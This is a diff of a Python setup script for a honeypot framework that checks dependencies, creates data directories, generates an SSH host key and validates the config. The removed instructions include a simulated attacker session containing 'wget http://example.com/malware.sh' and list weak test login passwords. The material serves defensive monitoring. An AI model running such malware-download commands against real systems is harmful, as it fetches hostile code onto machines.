@@ -1,178 +1,164 @@
 #!/usr/bin/env python3
 """
-Quick Start Script for Advanced Honeypot Network
-Run this to get started quickly
+PhantomTrap — quick start helper.
+
+Prepares a fresh checkout to run: verifies dependencies, creates the runtime
+data directories, generates an SSH host key, and confirms the committed config
+is present and valid. It does NOT write its own config — config/honeypot_config.json
+is the single source of truth.
 """
 
-import os
-import sys
 import json
+import os
+import subprocess
+import sys
 
-BANNER = """
-╔══════════════════════════════════════════════════════════════╗
-║                                                              ║
-║   🍯 Advanced Honeypot Network - Quick Start                ║
-║                                                              ║
-║   AI-Powered Distributed Honeypot System                    ║
-║                                                              ║
-╚══════════════════════════════════════════════════════════════╝
+REPO_ROOT = os.path.dirname(os.path.abspath(__file__))
+CONFIG_PATH = os.path.join(REPO_ROOT, "config", "honeypot_config.json")
+SSH_HOST_KEY = os.path.join(REPO_ROOT, "data", "ssh_host_key")
+
+BANNER = r"""
++==============================================================+
+|                                                              |
+|   PhantomTrap - Quick Start                                  |
+|   High-interaction honeypot framework                        |
+|                                                              |
++==============================================================+
 """
 
-def check_requirements():
-    """Check if requirements are installed"""
+REQUIRED_MODULES = [
+    ("asyncssh", "SSH honeypot"),
+    ("aiohttp", "HTTP honeypot / threat intel"),
+    ("sqlalchemy", "session database"),
+    ("aiosqlite", "async SQLite driver"),
+]
+
+DATA_DIRS = [
+    "data",
+    "data/malware",
+    "data/signatures",
+    "data/sessions",
+    "data/logs",
+]
+
+
+def check_requirements() -> bool:
+    """Verify the core runtime dependencies are importable."""
     print("[*] Checking requirements...")
-    
-    try:
-        import asyncssh
-        print("  ✓ asyncssh installed")
-    except ImportError:
-        print("  ✗ asyncssh not found")
-        print("    Install: pip install asyncssh")
+    missing = []
+    for module, purpose in REQUIRED_MODULES:
+        try:
+            __import__(module)
+            print(f"  [ok] {module} ({purpose})")
+        except ImportError:
+            print(f"  [!!] {module} not found ({purpose})")
+            missing.append(module)
+
+    if missing:
+        print("\n[!] Missing dependencies. Install everything with:")
+        print("    pip install -r requirements.txt")
         return False
-    
-    try:
-        import aiohttp
-        print("  ✓ aiohttp installed")
-    except ImportError:
-        print("  ✗ aiohttp not found")
-        print("    Install: pip install aiohttp")
-        return False
-    
     return True
 
-def setup_directories():
-    """Create necessary directories"""
-    print("\n[*] Setting up directories...")
-    
-    dirs = [
-        'data/malware',
-        'data/signatures',
-        'data/sessions',
-        'config'
-    ]
-    
-    for directory in dirs:
-        os.makedirs(directory, exist_ok=True)
-        print(f"  ✓ {directory}")
 
-def create_default_config():
-    """Create default configuration if not exists"""
-    config_path = 'config/honeypot_config.json'
-    
-    if os.path.exists(config_path):
-        print(f"\n[*] Config exists: {config_path}")
+def setup_directories() -> None:
+    """Create the runtime data directories."""
+    print("\n[*] Creating data directories...")
+    for directory in DATA_DIRS:
+        os.makedirs(os.path.join(REPO_ROOT, directory), exist_ok=True)
+        print(f"  [ok] {directory}")
+
+
+def generate_ssh_host_key() -> None:
+    """Generate the SSH host key the SSH honeypot needs, if absent."""
+    print("\n[*] Checking SSH host key...")
+    if os.path.exists(SSH_HOST_KEY):
+        print(f"  [ok] host key already present: {SSH_HOST_KEY}")
         return
-    
-    print(f"\n[*] Creating default config: {config_path}")
-    
-    config = {
-        "platform": {
-            "name": "Advanced Honeypot Network",
-            "version": "1.0.0"
-        },
-        "logging": {
-            "log_level": "INFO",
-            "log_file": "data/honeypot.log"
-        },
-        "honeypots": [
-            {
-                "type": "ssh",
-                "port": 2222,  # Non-privileged port for testing
-                "bind_address": "0.0.0.0",
-                "enabled": True
-            }
-        ],
-        "threat_intel": {
-            "enable_geolocation": True,
-            "check_reputation": False
-        },
-        "alerts": {
-            "enabled": True,
-            "min_threat_level": 2,
-            "channels": {
-                "console": {"enabled": True},
-                "file": {"enabled": True, "path": "data/alerts.log"}
-            }
-        }
-    }
-    
-    with open(config_path, 'w') as f:
-        json.dump(config, f, indent=2)
-    
-    print("  ✓ Default config created")
+    try:
+        subprocess.run(
+            ["ssh-keygen", "-t", "rsa", "-b", "2048", "-f", SSH_HOST_KEY, "-N", ""],
+            check=True,
+            capture_output=True,
+        )
+        print(f"  [ok] generated host key: {SSH_HOST_KEY}")
+    except (subprocess.CalledProcessError, FileNotFoundError) as e:
+        print(f"  [!!] could not generate host key ({e}).")
+        print("       The honeypot will generate one on first run instead.")
 
-def show_instructions():
-    """Show usage instructions"""
-    print("""
-╔══════════════════════════════════════════════════════════════╗
-║   Setup Complete! Here's how to use it:                     ║
-╚══════════════════════════════════════════════════════════════╝
 
-1️⃣  Test SSH Honeypot (Standalone):
-   
-   python honeypots/ssh_honeypot.py
-   
-   Then connect:
-   ssh root@localhost -p 2222
-   Password: root, 123456, or admin
+def check_config() -> bool:
+    """Confirm the committed config exists and is valid JSON."""
+    print("\n[*] Checking configuration...")
+    if not os.path.isfile(CONFIG_PATH):
+        print(f"  [!!] config not found: {CONFIG_PATH}")
+        return False
+    try:
+        with open(CONFIG_PATH) as f:
+            config = json.load(f)
+    except json.JSONDecodeError as e:
+        print(f"  [!!] config is not valid JSON: {e}")
+        return False
 
-2️⃣  Run Full System:
-   
-   python core/manager.py
-   
-   (Requires root for port 22, or use port 2222 for testing)
+    enabled = [
+        hp.get("type") for hp in config.get("honeypots", []) if hp.get("enabled")
+    ]
+    print(f"  [ok] config valid: {CONFIG_PATH}")
+    print(f"  [ok] enabled honeypots: {', '.join(enabled) or 'none'}")
 
-3️⃣  Test Attack Simulation:
-   
-   ssh root@localhost -p 2222
-   > ls
-   > whoami  
-   > wget http://example.com/malware.sh
-   > exit
+    dash = config.get("dashboard", {})
+    if dash.get("password") == "changeme123":
+        print(
+            "  [!!] dashboard is using the default password — change "
+            "'dashboard.password' before exposing it."
+        )
+    return True
 
-4️⃣  View Captured Data:
-   
-   - Sessions: data/sessions/
-   - Malware:  data/malware/
-   - Alerts:   data/alerts.log
-   - YARA:     data/signatures/
 
-5️⃣  Configure:
-   
-   Edit: config/honeypot_config.json
-   
-   - Enable/disable services
-   - Change ports
-   - Setup email/Telegram alerts
-   - Add API keys for threat intel
+def show_instructions() -> None:
+    print(
+        """
++==============================================================+
+|   Setup complete. Next steps:                                |
++==============================================================+
 
-⚠️  IMPORTANT:
-   - Only deploy on networks you own
-   - Ensure proper isolation
-   - Monitor for abuse
-   - Review data regularly
+  1. Review config/honeypot_config.json
+       - enable/disable services, change ports
+       - set the dashboard password (default is insecure)
+       - add alerting / threat-intel API keys
 
-📚 Documentation: README.md
+  2. Run the full system (SSH on port 22 needs root):
+       sudo python3 core/manager.py
 
-🚀 Ready to catch some hackers!
-""")
+     For unprivileged testing, set the SSH port to 2222 in the
+     config and run without sudo:
+       python3 core/manager.py
 
-def main():
-    """Main setup function"""
+  3. Open the dashboard:
+       http://127.0.0.1:8080   (default user: admin)
+
+  Captured data:
+       data/sessions.db   sessions, commands, credentials
+       data/malware/      captured payloads (if fetch_downloads is on)
+       data/signatures/   generated YARA rules
+       data/alerts.log    alert history
+
+  WARNING: deploy only on infrastructure you own or are
+  authorized to monitor, and ensure proper network isolation.
+"""
+    )
+
+
+def main() -> None:
     print(BANNER)
-    
-    # Check requirements
     if not check_requirements():
-        print("\n[!] Please install requirements:")
-        print("    pip install -r requirements.txt")
         sys.exit(1)
-    
-    # Setup
     setup_directories()
-    create_default_config()
-    
-    # Show instructions
+    generate_ssh_host_key()
+    if not check_config():
+        sys.exit(1)
     show_instructions()
+
 
 if __name__ == "__main__":
     main()
